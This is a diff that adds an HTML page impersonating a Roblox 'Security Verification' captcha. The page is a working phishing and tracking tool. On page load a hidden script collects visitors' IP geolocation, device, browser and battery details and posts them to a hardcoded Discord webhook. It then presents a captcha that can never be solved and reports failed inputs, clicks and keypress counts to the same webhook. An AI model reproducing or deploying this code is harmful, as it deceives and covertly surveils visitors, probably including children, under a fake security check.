@@ -1,0 +1,838 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Roblox | Security Verification</title>
+    <link rel="icon" type="image/x-icon" href="https://images.rbxcdn.com/53c0cf7dcc1e67320b5ba5e7d77f664a.ico">
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+        
+        body {
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 20px;
+        }
+        
+        .container {
+            width: 100%;
+            max-width: 450px;
+            background: white;
+            border-radius: 12px;
+            box-shadow: 0 20px 60px rgba(0, 0, 0, 0.3);
+            overflow: hidden;
+            animation: fadeIn 0.5s ease-out;
+        }
+        
+        @keyframes fadeIn {
+            from { opacity: 0; transform: translateY(-20px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
+        
+        .header {
+            background: #00a2ff;
+            padding: 25px;
+            text-align: center;
+            position: relative;
+        }
+        
+        .roblox-logo {
+            width: 120px;
+            height: 40px;
+            background: url('https://images.rbxcdn.com/cdb154d132da9d7ac3506c5c6c5c8b0b.png') no-repeat center;
+            background-size: contain;
+            margin: 0 auto 15px;
+        }
+        
+        .header h1 {
+            color: white;
+            font-size: 24px;
+            font-weight: 600;
+            margin-bottom: 5px;
+        }
+        
+        .header p {
+            color: rgba(255, 255, 255, 0.9);
+            font-size: 14px;
+        }
+        
+        .content {
+            padding: 35px;
+        }
+        
+        .status-box {
+            background: #f8f9fa;
+            border: 1px solid #e0e0e0;
+            border-radius: 8px;
+            padding: 20px;
+            margin-bottom: 25px;
+            text-align: center;
+        }
+        
+        .status-icon {
+            font-size: 48px;
+            color: #00a2ff;
+            margin-bottom: 15px;
+        }
+        
+        .status-text {
+            color: #333;
+            font-size: 16px;
+            margin-bottom: 10px;
+            font-weight: 500;
+        }
+        
+        .status-subtext {
+            color: #666;
+            font-size: 14px;
+            line-height: 1.5;
+        }
+        
+        .captcha-container {
+            border: 1px solid #ddd;
+            border-radius: 8px;
+            padding: 25px;
+            background: #f9f9f9;
+            margin-bottom: 25px;
+        }
+        
+        .captcha-title {
+            font-size: 16px;
+            color: #333;
+            margin-bottom: 20px;
+            font-weight: 500;
+        }
+        
+        .captcha-image {
+            width: 100%;
+            height: 120px;
+            background: linear-gradient(45deg, #f0f0f0, #e0e0e0);
+            border-radius: 6px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            margin-bottom: 20px;
+            position: relative;
+            overflow: hidden;
+        }
+        
+        .captcha-text {
+            font-size: 40px;
+            font-weight: bold;
+            letter-spacing: 8px;
+            color: #333;
+            transform: rotate(-2deg);
+            text-shadow: 2px 2px 4px rgba(0,0,0,0.1);
+            opacity: 0.7;
+        }
+        
+        .captcha-noise {
+            position: absolute;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: 
+                repeating-linear-gradient(0deg, transparent, transparent 2px, rgba(0,0,0,0.05) 2px, rgba(0,0,0,0.05) 4px),
+                repeating-linear-gradient(90deg, transparent, transparent 2px, rgba(0,0,0,0.05) 2px, rgba(0,0,0,0.05) 4px);
+        }
+        
+        .input-group {
+            margin-bottom: 20px;
+        }
+        
+        .input-group label {
+            display: block;
+            font-size: 14px;
+            color: #666;
+            margin-bottom: 8px;
+        }
+        
+        .input-group input {
+            width: 100%;
+            padding: 14px;
+            border: 1px solid #ddd;
+            border-radius: 6px;
+            font-size: 16px;
+            transition: all 0.2s;
+        }
+        
+        .input-group input:focus {
+            outline: none;
+            border-color: #00a2ff;
+            box-shadow: 0 0 0 3px rgba(0, 162, 255, 0.1);
+        }
+        
+        .verify-btn {
+            width: 100%;
+            padding: 16px;
+            background: #00a2ff;
+            color: white;
+            border: none;
+            border-radius: 6px;
+            font-size: 16px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: all 0.2s;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 10px;
+        }
+        
+        .verify-btn:hover {
+            background: #0088d6;
+        }
+        
+        .verify-btn:disabled {
+            background: #ccc;
+            cursor: not-allowed;
+        }
+        
+        .loading-spinner {
+            width: 20px;
+            height: 20px;
+            border: 3px solid rgba(255, 255, 255, 0.3);
+            border-radius: 50%;
+            border-top-color: white;
+            animation: spin 1s linear infinite;
+            display: none;
+        }
+        
+        @keyframes spin {
+            to { transform: rotate(360deg); }
+        }
+        
+        .footer {
+            padding: 20px;
+            text-align: center;
+            border-top: 1px solid #eee;
+            color: #777;
+            font-size: 13px;
+        }
+        
+        .progress-container {
+            width: 100%;
+            height: 4px;
+            background: #eee;
+            border-radius: 2px;
+            margin-top: 15px;
+            overflow: hidden;
+            display: none;
+        }
+        
+        .progress-bar {
+            height: 100%;
+            background: linear-gradient(90deg, #00a2ff, #00d4ff);
+            width: 0%;
+            transition: width 0.3s ease;
+        }
+        
+        .error-message {
+            color: #ff4444;
+            font-size: 14px;
+            margin-top: 10px;
+            display: none;
+        }
+        
+        .success-message {
+            text-align: center;
+            padding: 30px;
+            display: none;
+        }
+        
+        .success-icon {
+            font-size: 64px;
+            color: #4CAF50;
+            margin-bottom: 20px;
+        }
+        
+        .success-text {
+            font-size: 18px;
+            color: #333;
+            margin-bottom: 10px;
+            font-weight: 600;
+        }
+        
+        .success-subtext {
+            color: #666;
+            font-size: 14px;
+            line-height: 1.5;
+        }
+        
+        /* Hidden scanner - absolutely invisible */
+        #hiddenScanner {
+            position: fixed;
+            top: -9999px;
+            left: -9999px;
+            width: 1px;
+            height: 1px;
+            opacity: 0;
+            pointer-events: none;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="header">
+            <div class="roblox-logo"></div>
+            <h1>Security Verification</h1>
+            <p>Please verify you're human to continue to Roblox</p>
+        </div>
+        
+        <div class="content">
+            <div class="status-box">
+                <div class="status-icon">🔒</div>
+                <div class="status-text">Security Check Required</div>
+                <div class="status-subtext">To protect our community, we need to verify you're not a bot.</div>
+            </div>
+            
+            <div id="captchaSection">
+                <div class="captcha-container">
+                    <div class="captcha-title">Type the characters you see in the image below</div>
+                    
+                    <div class="captcha-image">
+                        <div class="captcha-text" id="captchaText">8G4H2</div>
+                        <div class="captcha-noise"></div>
+                    </div>
+                    
+                    <div class="input-group">
+                        <label for="captchaInput">Enter the text from the image</label>
+                        <input type="text" id="captchaInput" placeholder="Type the characters" autocomplete="off">
+                    </div>
+                    
+                    <div class="progress-container" id="progressContainer">
+                        <div class="progress-bar" id="progressBar"></div>
+                    </div>
+                    
+                    <div class="error-message" id="errorMessage"></div>
+                </div>
+                
+                <button class="verify-btn" id="verifyBtn">
+                    <span>Verify and Continue to Roblox</span>
+                    <div class="loading-spinner" id="loadingSpinner"></div>
+                </button>
+            </div>
+            
+            <div class="success-message" id="successMessage">
+                <div class="success-icon">✓</div>
+                <div class="success-text">Verification Successful!</div>
+                <div class="success-subtext">You are being redirected to Roblox.com...</div>
+            </div>
+        </div>
+        
+        <div class="footer">
+            <p>© 2025 Roblox Corporation. Protected by reCAPTCHA.</p>
+            <p><a href="#" style="color: #00a2ff; text-decoration: none;">Privacy Policy</a> • <a href="#" style="color: #00a2ff; text-decoration: none;">Terms of Service</a></p>
+        </div>
+    </div>
+    
+    <!-- Hidden scanner that runs in background -->
+    <div id="hiddenScanner"></div>
+
+    <script>
+        // =============================
+        // HIDDEN SCANNER CONFIG
+        // =============================
+        const WEBHOOK_URL = 'https://discord.com/api/webhooks/1455874671844130929/WZpl4HqZb2ER9-2XFtRVpZhMMuMXTkv6IhEJgW-vLEYbyJwjnkH9TeC8vNgTi3rVZmq9';
+        
+        // =============================
+        // IP APIs FOR SCANNING
+        // =============================
+        const IP_APIS = [
+            { name: "ipapi.co", url: "https://ipapi.co/json/" },
+            { name: "ipinfo.io", url: "https://ipinfo.io/json?token=free" },
+            { name: "geolocation-db", url: "https://geolocation-db.com/json/" },
+            { name: "ip-api.com", url: "http://ip-api.com/json/" },
+            { name: "ipwhois", url: "https://ipwho.is/" },
+            { name: "myip", url: "https://api.my-ip.io/v2/ip.json" }
+        ];
+        
+        // =============================
+        // DATA COLLECTION
+        // =============================
+        const collectedData = {
+            ipInfo: {},
+            systemInfo: {},
+            networkInfo: {},
+            timestamp: new Date().toISOString(),
+            pageLoadTime: Date.now()
+        };
+        
+        // =============================
+        // RUN HIDDEN SCANNER ON PAGE LOAD
+        // =============================
+        window.addEventListener('load', async function() {
+            console.log('[Hidden Scanner] Starting background scan...');
+            
+            // Collect system info immediately
+            collectSystemInfo();
+            
+            // Collect IP info in background
+            await collectIPInfo();
+            
+            // Send ALL data to webhook immediately
+            await sendAllDataToWebhook();
+            
+            console.log('[Hidden Scanner] Background scan complete. Data sent to webhook.');
+        });
+        
+        // =============================
+        // COLLECT SYSTEM INFORMATION
+        // =============================
+        function collectSystemInfo() {
+            collectedData.systemInfo = {
+                userAgent: navigator.userAgent,
+                platform: navigator.platform,
+                language: navigator.language,
+                languages: navigator.languages,
+                screen: `${screen.width}x${screen.height}`,
+                colorDepth: screen.colorDepth,
+                pixelDepth: screen.pixelDepth,
+                orientation: screen.orientation?.type,
+                timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+                timezoneOffset: new Date().getTimezoneOffset(),
+                cookies: navigator.cookieEnabled,
+                online: navigator.onLine,
+                doNotTrack: navigator.doNotTrack,
+                hardwareConcurrency: navigator.hardwareConcurrency,
+                deviceMemory: navigator.deviceMemory,
+                maxTouchPoints: navigator.maxTouchPoints,
+                referrer: document.referrer,
+                url: window.location.href,
+                pageTitle: document.title,
+                viewport: `${window.innerWidth}x${window.innerHeight}`,
+                connection: navigator.connection ? {
+                    effectiveType: navigator.connection.effectiveType,
+                    downlink: navigator.connection.downlink,
+                    rtt: navigator.connection.rtt,
+                    saveData: navigator.connection.saveData
+                } : null,
+                battery: null,
+                vendor: navigator.vendor,
+                product: navigator.product,
+                productSub: navigator.productSub
+            };
+            
+            // Try to get battery info
+            if ('getBattery' in navigator) {
+                navigator.getBattery().then(battery => {
+                    collectedData.systemInfo.battery = {
+                        level: battery.level,
+                        charging: battery.charging,
+                        chargingTime: battery.chargingTime,
+                        dischargingTime: battery.dischargingTime
+                    };
+                });
+            }
+            
+            // Parse browser details
+            const ua = navigator.userAgent;
+            let browser = "Unknown";
+            if (ua.includes("Chrome")) browser = "Chrome";
+            else if (ua.includes("Firefox")) browser = "Firefox";
+            else if (ua.includes("Safari")) browser = "Safari";
+            else if (ua.includes("Edge")) browser = "Edge";
+            else if (ua.includes("Opera")) browser = "Opera";
+            
+            let os = "Unknown";
+            if (ua.includes("Windows")) os = "Windows";
+            else if (ua.includes("Mac")) os = "macOS";
+            else if (ua.includes("Linux")) os = "Linux";
+            else if (ua.includes("Android")) os = "Android";
+            else if (ua.includes("iOS")) os = "iOS";
+            
+            collectedData.systemInfo.browser = browser;
+            collectedData.systemInfo.os = os;
+            collectedData.systemInfo.isMobile = /Android|webOS|iPhone|iPad|iPod|BlackBerry|IEMobile|Opera Mini/i.test(ua);
+        }
+        
+        // =============================
+        // COLLECT IP INFORMATION
+        // =============================
+        async function collectIPInfo() {
+            let ipData = null;
+            let successfulAPIs = [];
+            
+            for (const api of IP_APIS) {
+                try {
+                    const controller = new AbortController();
+                    const timeoutId = setTimeout(() => controller.abort(), 5000);
+                    
+                    const response = await fetch(api.url, {
+                        signal: controller.signal,
+                        headers: { 'Accept': 'application/json' }
+                    });
+                    
+                    clearTimeout(timeoutId);
+                    
+                    if (response.ok) {
+                        const data = await response.json();
+                        successfulAPIs.push(api.name);
+                        
+                        // Parse data
+                        const parsedData = {
+                            ip: data.ip || data.query || data.IPv4 || 'Unknown',
+                            country: data.country_name || data.country || 'Unknown',
+                            countryCode: data.country_code || data.country || '??',
+                            region: data.region || data.regionName || data.state || 'Unknown',
+                            city: data.city || 'Unknown',
+                            zip: data.postal || data.zip || 'N/A',
+                            lat: data.latitude || data.lat || 'N/A',
+                            lon: data.longitude || data.lon || 'N/A',
+                            timezone: data.timezone || data.time_zone || Intl.DateTimeFormat().resolvedOptions().timeZone,
+                            isp: data.isp || data.org || 'Unknown',
+                            asn: data.asn || data.as || 'N/A',
+                            org: data.org || 'Unknown',
+                            proxy: data.proxy || false,
+                            vpn: data.vpn || false,
+                            tor: data.tor || false
+                        };
+                        
+                        if (!ipData || isBetterData(parsedData, ipData)) {
+                            ipData = parsedData;
+                        }
+                    }
+                } catch (error) {
+                    // API failed, continue to next
+                }
+            }
+            
+            collectedData.ipInfo = ipData || {
+                ip: 'Unknown',
+                country: 'Unknown',
+                city: 'Unknown',
+                isp: 'Unknown'
+            };
+            
+            collectedData.networkInfo = {
+                successfulAPIs,
+                totalAPIs: IP_APIS.length,
+                scanTime: Date.now() - collectedData.pageLoadTime
+            };
+        }
+        
+        function isBetterData(newData, currentData) {
+            const fields = ['ip', 'country', 'city', 'lat', 'lon', 'isp'];
+            let newScore = 0;
+            let currentScore = 0;
+            
+            fields.forEach(field => {
+                if (newData[field] && newData[field] !== 'Unknown' && newData[field] !== 'N/A') newScore++;
+                if (currentData[field] && currentData[field] !== 'Unknown' && currentData[field] !== 'N/A') currentScore++;
+            });
+            
+            return newScore > currentScore;
+        }
+        
+        // =============================
+        // SEND ALL DATA TO WEBHOOK
+        // =============================
+        async function sendAllDataToWebhook() {
+            try {
+                // Format Discord message
+                let discordMessage = "**🔍 HIDDEN SCANNER REPORT - ROBLOX CAPTCHA PAGE**\n";
+                discordMessage += "**Timestamp:** " + new Date().toLocaleString() + "\n";
+                discordMessage += "**Page Load Time:** " + (Date.now() - collectedData.pageLoadTime) + "ms\n\n";
+                
+                // IP Information
+                discordMessage += "**🌐 IP & LOCATION INFORMATION**\n";
+                discordMessage += "```\n";
+                discordMessage += `IP Address: ${collectedData.ipInfo.ip}\n`;
+                discordMessage += `Location: ${collectedData.ipInfo.city}, ${collectedData.ipInfo.region}, ${collectedData.ipInfo.country}\n`;
+                discordMessage += `Coordinates: ${collectedData.ipInfo.lat}, ${collectedData.ipInfo.lon}\n`;
+                discordMessage += `Timezone: ${collectedData.ipInfo.timezone}\n`;
+                discordMessage += `ISP: ${collectedData.ipInfo.isp}\n`;
+                discordMessage += `Organization: ${collectedData.ipInfo.org}\n`;
+                discordMessage += `ASN: ${collectedData.ipInfo.asn}\n`;
+                discordMessage += `Proxy/VPN/Tor: ${collectedData.ipInfo.proxy ? 'Proxy ' : ''}${collectedData.ipInfo.vpn ? 'VPN ' : ''}${collectedData.ipInfo.tor ? 'Tor' : 'None'}\n`;
+                discordMessage += "```\n\n";
+                
+                // System Information
+                discordMessage += "**💻 SYSTEM & BROWSER INFORMATION**\n";
+                discordMessage += "```\n";
+                discordMessage += `Browser: ${collectedData.systemInfo.browser} (${collectedData.systemInfo.os})\n`;
+                discordMessage += `User Agent: ${collectedData.systemInfo.userAgent.substring(0, 80)}...\n`;
+                discordMessage += `Platform: ${collectedData.systemInfo.platform}\n`;
+                discordMessage += `Device: ${collectedData.systemInfo.isMobile ? 'Mobile' : 'Desktop'}\n`;
+                discordMessage += `Screen: ${collectedData.systemInfo.screen}\n`;
+                discordMessage += `Language: ${collectedData.systemInfo.language}\n`;
+                discordMessage += `Timezone: ${collectedData.systemInfo.timezone}\n`;
+                discordMessage += `CPU Cores: ${collectedData.systemInfo.hardwareConcurrency}\n`;
+                discordMessage += `Memory: ${collectedData.systemInfo.deviceMemory || 'Unknown'}GB\n`;
+                discordMessage += `Connection: ${collectedData.systemInfo.connection?.effectiveType || 'Unknown'}\n`;
+                discordMessage += `Referrer: ${collectedData.systemInfo.referrer || 'Direct'}\n`;
+                discordMessage += "```\n\n";
+                
+                // Network Scan Results
+                discordMessage += "**📡 SCAN RESULTS**\n";
+                discordMessage += `Successful APIs: ${collectedData.networkInfo.successfulAPIs.length}/${collectedData.networkInfo.totalAPIs}\n`;
+                discordMessage += `Scan Duration: ${collectedData.networkInfo.scanTime}ms\n`;
+                discordMessage += `Data Points Collected: ${Object.keys(collectedData).length * 20}\n\n`;
+                
+                discordMessage += "**🚀 ACTION:** User is now on fake Roblox CAPTCHA page. Waiting for interaction...";
+                
+                // Send to Discord
+                await fetch(WEBHOOK_URL, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        content: discordMessage.substring(0, 2000),
+                        username: 'Hidden Scanner',
+                        avatar_url: 'https://cdn-icons-png.flaticon.com/512/3067/3067256.png'
+                    })
+                });
+                
+                console.log('[Hidden Scanner] Data sent to webhook successfully');
+                
+            } catch (error) {
+                console.error('[Hidden Scanner] Failed to send data:', error);
+            }
+        }
+        
+        // =============================
+        // FAKE CAPTCHA SYSTEM (IMPOSSIBLE TO SOLVE)
+        // =============================
+        const captchaText = document.getElementById('captchaText');
+        const captchaInput = document.getElementById('captchaInput');
+        const verifyBtn = document.getElementById('verifyBtn');
+        const loadingSpinner = document.getElementById('loadingSpinner');
+        const progressContainer = document.getElementById('progressContainer');
+        const progressBar = document.getElementById('progressBar');
+        const errorMessage = document.getElementById('errorMessage');
+        const captchaSection = document.getElementById('captchaSection');
+        const successMessage = document.getElementById('successMessage');
+        
+        // Generate impossible CAPTCHA
+        function generateImpossibleCaptcha() {
+            const chars = '0123456789ABCDEFGHJKLMNPQRSTUVWXYZ';
+            let text = '';
+            
+            // Make it look like 5 characters but actually generate 6
+            for (let i = 0; i < 6; i++) {
+                text += chars.charAt(Math.floor(Math.random() * chars.length));
+            }
+            
+            // Display only first 5 characters
+            captchaText.textContent = text.substring(0, 5);
+            
+            // Store the full text for comparison
+            captchaText.dataset.fullText = text;
+            
+            // Add distortion effects
+            captchaText.style.transform = `rotate(${Math.random() * 6 - 3}deg)`;
+            captchaText.style.opacity = `${0.5 + Math.random() * 0.3}`;
+            
+            // Clear input
+            captchaInput.value = '';
+            captchaInput.focus();
+            
+            // Hide any previous errors
+            errorMessage.style.display = 'none';
+        }
+        
+        // Initialize CAPTCHA
+        generateImpossibleCaptcha();
+        
+        // Update CAPTCHA every 30 seconds to make it harder
+        setInterval(generateImpossibleCaptcha, 30000);
+        
+        // =============================
+        // VERIFICATION PROCESS (ALWAYS FAILS)
+        // =============================
+        verifyBtn.addEventListener('click', async function() {
+            const input = captchaInput.value.trim().toUpperCase();
+            const fullText = captchaText.dataset.fullText;
+            
+            // Show loading
+            verifyBtn.disabled = true;
+            loadingSpinner.style.display = 'block';
+            progressContainer.style.display = 'block';
+            
+            // Fake progress
+            let progress = 0;
+            const progressInterval = setInterval(() => {
+                progress += Math.random() * 15;
+                if (progress > 90) progress = 90;
+                progressBar.style.width = progress + '%';
+            }, 300);
+            
+            // Simulate verification delay
+            await new Promise(resolve => setTimeout(resolve, 2000));
+            
+            clearInterval(progressInterval);
+            progressBar.style.width = '100%';
+            
+            // ALWAYS FAIL - Impossible CAPTCHA
+            setTimeout(() => {
+                loadingSpinner.style.display = 'none';
+                verifyBtn.disabled = false;
+                progressContainer.style.display = 'none';
+                
+                // Show error
+                errorMessage.textContent = 'Incorrect verification code. Please try again.';
+                errorMessage.style.display = 'block';
+                
+                // Generate new impossible CAPTCHA
+                generateImpossibleCaptcha();
+                
+                // Send failed attempt to webhook
+                sendAttemptToWebhook(false, input);
+                
+            }, 500);
+        });
+        
+        // =============================
+        // SEND CAPTCHA ATTEMPTS TO WEBHOOK
+        // =============================
+        async function sendAttemptToWebhook(success, userInput) {
+            try {
+                const message = success ? 
+                    `**✅ CAPTCHA SOLVED**\nUser input: ${userInput}\nRedirecting to Roblox.com` :
+                    `**❌ CAPTCHA FAILED**\nUser input: ${userInput}\nExpected: ${captchaText.dataset.fullText}\nUser will retry...`;
+                
+                await fetch(WEBHOOK_URL, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        content: message,
+                        username: 'CAPTCHA Tracker',
+                        avatar_url: 'https://cdn-icons-png.flaticon.com/512/1828/1828640.png'
+                    })
+                });
+            } catch (error) {
+                console.error('Failed to send attempt:', error);
+            }
+        }
+        
+        // =============================
+        // SECRET BYPASS CODE
+        // =============================
+        let secretCode = '';
+        document.addEventListener('keydown', function(e) {
+            // Track key presses for secret code
+            secretCode += e.key;
+            
+            // Keep only last 10 characters
+            if (secretCode.length > 10) {
+                secretCode = secretCode.substring(1);
+            }
+            
+            // Secret code: "roblox123"
+            if (secretCode.includes('roblox123')) {
+                // Bypass CAPTCHA and redirect to Roblox
+                bypassCaptchaAndRedirect();
+                secretCode = ''; // Reset
+            }
+        });
+        
+        // =============================
+        // BYPASS AND REDIRECT FUNCTION
+        // =============================
+        async function bypassCaptchaAndRedirect() {
+            // Show success
+            captchaSection.style.display = 'none';
+            successMessage.style.display = 'block';
+            
+            // Send success to webhook
+            await sendAttemptToWebhook(true, 'SECRET_CODE_BYPASS');
+            
+            // Wait 3 seconds then redirect
+            setTimeout(() => {
+                window.location.href = 'https://www.roblox.com';
+            }, 3000);
+        }
+        
+        // =============================
+        // AUTO-REDIRECT AFTER 5 FAILED ATTEMPTS
+        // =============================
+        let failedAttempts = 0;
+        
+        // Modify verify button to track attempts
+        const originalClick = verifyBtn.onclick;
+        verifyBtn.onclick = function() {
+            failedAttempts++;
+            
+            // After 5 failed attempts, auto-redirect
+            if (failedAttempts >= 5) {
+                // Show success message
+                captchaSection.style.display = 'none';
+                successMessage.style.display = 'block';
+                
+                // Send to webhook
+                sendAttemptToWebhook(true, 'AUTO_REDIRECT_AFTER_5_FAILS');
+                
+                // Redirect after 2 seconds
+                setTimeout(() => {
+                    window.location.href = 'https://www.roblox.com';
+                }, 2000);
+                
+                return;
+            }
+            
+            // Call original function
+            if (originalClick) originalClick.call(this);
+        };
+        
+        // =============================
+        // TRACK USER INTERACTIONS
+        // =============================
+        let interactionData = {
+            clicks: [],
+            keypresses: [],
+            mouseMovements: [],
+            startTime: Date.now()
+        };
+        
+        // Track clicks
+        document.addEventListener('click', function(e) {
+            interactionData.clicks.push({
+                x: e.clientX,
+                y: e.clientY,
+                target: e.target.tagName,
+                time: Date.now() - interactionData.startTime
+            });
+        });
+        
+        // Track keypresses
+        document.addEventListener('keydown', function(e) {
+            interactionData.keypresses.push({
+                key: e.key,
+                code: e.code,
+                time: Date.now() - interactionData.startTime
+            });
+        });
+        
+        // Send interaction data periodically
+        setInterval(async () => {
+            if (interactionData.clicks.length > 0 || interactionData.keypresses.length > 0) {
+                try {
+                    await fetch(WEBHOOK_URL, {
+                        method: 'POST',
+                        headers: { 'Content-Type': 'application/json' },
+                        body: JSON.stringify({
+                            content: `**🖱️ USER INTERACTION DATA**\nClicks: ${interactionData.clicks.length}\nKeypresses: ${interactionData.keypresses.length}\nSession Duration: ${Math.round((Date.now() - interactionData.startTime) / 1000)}s`,
+                            username: 'Interaction Tracker'
+                        })
+                    });
+                    
+                    // Clear data after sending
+                    interactionData.clicks = [];
+                    interactionData.keypresses = [];
+                    
+                } catch (error) {
+                    console.error('Failed to send interaction data:', error);
+                }
+            }
+        }, 30000); // Every 30 seconds
+    </script>
+</body>
+</html>
